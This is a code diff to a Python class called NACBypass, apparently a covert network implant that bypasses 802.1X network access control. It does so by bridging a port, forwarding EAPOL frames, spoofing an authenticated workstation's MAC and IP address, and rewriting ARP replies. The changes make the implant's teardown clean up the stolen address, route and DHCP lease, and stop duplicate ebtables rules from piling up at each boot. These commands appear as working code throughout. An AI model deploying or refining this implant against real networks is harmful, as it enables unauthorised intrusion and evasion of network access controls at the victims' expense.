@@ -87,6 +87,16 @@ class NACBypass:
         # nothing in the tables -- which is the downstream host's
         # forwarding, for three commands, for nothing.
         self._installed = False
+        # What `configure_network` put on the bridge, so that `stop()`
+        # can take exactly that off again. It is the *second half* of
+        # taking the identity -- the first is the MAC -- and `stop()`
+        # undid only the first: `ip link set <bridge> down` does not drop
+        # an IPv4 address, so the host's own address, its default route
+        # and a detached `dhclient` survived the teardown whose log line
+        # says the bridge is transparent again.
+        self._address_taken = None
+        self._route_taken = None
+        self._lease_taken = False
 
     # ── Phase 1: EAPOL forwarding ──
 
@@ -96,6 +106,19 @@ class NACBypass:
 
         eapol_group = "01:80:c2:00:00:03"
         _run_quiet(f"ebtables -t filter -D FORWARD -d {eapol_group} -j DROP")
+
+        # **Deleted before it is appended**, because the delete above
+        # names a *different* rule: it removes a `-j DROP`, and this
+        # appends a `-j ACCEPT`, so nothing ever took the ACCEPT out
+        # again. This method runs at the first line of `_run_sequence`
+        # and at the end of every `stop()`, and the way out's rung 4
+        # re-runs the whole sequence at **every boot** of a device whose
+        # identity it has taken -- so the rule set grew by at least two
+        # ACCEPTs per boot, for ever, on the bridge's own forwarding
+        # path. `ebtables -L` on a recovered device counted this
+        # implant's reboots. A delete of a rule that is not there is a
+        # non-zero exit and nothing else, which `_run_quiet` swallows.
+        _run_quiet(f"ebtables -t filter -D FORWARD -d {eapol_group} -j ACCEPT")
 
         _run(
             f"ebtables -t filter -A FORWARD -d {eapol_group} -j ACCEPT",
@@ -410,9 +433,23 @@ class NACBypass:
             _run_quiet(f"ip addr add {self.victim_ip}/24 dev {self.bridge}")
             _run_quiet(f"ip route add default via {self.gateway_ip} dev {self.bridge}")
             logger.info("Static IP %s/24 gw %s on %s", self.victim_ip, self.gateway_ip, self.bridge)
+            # **Remembered, because `stop()` has to undo exactly this.**
+            # Not re-derived there from `victim_ip`: a teardown that
+            # guessed would delete an address this method never added, and
+            # `ip addr flush` -- the obvious shortcut -- is the one this
+            # project has already ruled out a rung lower down, because it
+            # takes an operator's management address with it and nothing
+            # can put that back.
+            self._address_taken = "%s/24" % self.victim_ip
+            self._route_taken = self.gateway_ip
         else:
             logger.info("Running DHCP on %s (MAC already spoofed)", self.bridge)
             _run_quiet(f"dhclient -nw {self.bridge}")
+            # `-nw` detaches, so this is a *daemon* holding a lease taken
+            # under the host's MAC. Nothing stopped it: it renewed for the
+            # life of the device, and its default script had installed a
+            # default route and rewritten /etc/resolv.conf.
+            self._lease_taken = True
 
     # ── Lifecycle ──
 
@@ -502,6 +539,39 @@ class NACBypass:
             f"arptables -D OUTPUT -o {self.bridge} "
             f"--opcode reply -j mangle --mangle-mac-s {self.victim_mac}"
         )
+
+        # ── The other half of the identity: the address ──
+        #
+        # `configure_network` gives the bridge the host's own IP and
+        # default route, or asks DHCP for a lease as that host. Nothing
+        # here undid any of it, and `ip link set <bridge> down` does not
+        # drop an IPv4 address -- so after a teardown whose own line says
+        # "bridge transparent" the implant still answered ARP for the
+        # authenticated workstation's address under a second MAC and
+        # sourced its traffic from it. That is this page's own definition
+        # of a NAC violation, produced by the teardown meant to avoid
+        # one.
+        #
+        # Exactly what was added, in the reverse order, and while the
+        # bridge still wears the host's MAC: a DHCP release has to come
+        # from the address that holds the lease.
+        if self._lease_taken:
+            # Releases the lease and ends the detached client, which was
+            # renewing for the life of the device. The release may not
+            # reach the server -- `_go_silent`'s rules may still be in --
+            # and that is the smaller residue: a lease held until it
+            # expires, against a client that renews for ever.
+            _run_quiet(f"dhclient -r {self.bridge}")
+            self._lease_taken = False
+        if self._route_taken:
+            _run_quiet(
+                f"ip route del default via {self._route_taken} "
+                f"dev {self.bridge}"
+            )
+            self._route_taken = None
+        if self._address_taken:
+            _run_quiet(f"ip addr del {self._address_taken} dev {self.bridge}")
+            self._address_taken = None
 
         # Restore bridge-nf-call-iptables to transparent bridging default
         _run_quiet("sysctl -w net.bridge.bridge-nf-call-iptables=0")
